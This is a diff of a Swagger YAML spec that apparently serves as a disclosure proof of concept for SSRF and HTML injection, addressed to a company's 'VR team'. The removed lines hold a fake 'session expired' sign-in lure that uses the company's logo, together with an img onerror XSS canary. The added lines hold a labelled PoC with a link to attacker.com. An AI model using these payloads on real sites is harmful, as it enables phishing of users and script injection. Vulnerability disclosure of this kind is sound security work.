@@ -1,16 +1,14 @@
 swagger: '2.0'
 info:
-  title: Session expired
+  title: SSRF ==> HTML injection 
   description: |
-    <h2>Your session has expired</h2>
-    <p>Please sign in again to continue.</p>
-    <p><a href="https://ecase.onevr.vrse.cloud">Sign in</a></p>
-    <img src="https://www.vr.fi/_next/static/media/staticVRLogo.32xb2d90lpepy.svg" width="160" alt="VR">
-    <!-- canary -->
-    <img src="x" onerror="document.title='XSS'">
+    <h2>PoC for VR team</h2>
+    <p>SSRF + HTML injection</p>
+    <a href="https://attacker.com/">click for PoC</a>
+    <img src=x>
   version: "1.0"
 paths:
-  /auth/session:
+  /Attacker/PoC:
     get:
       summary: Continue
       responses:
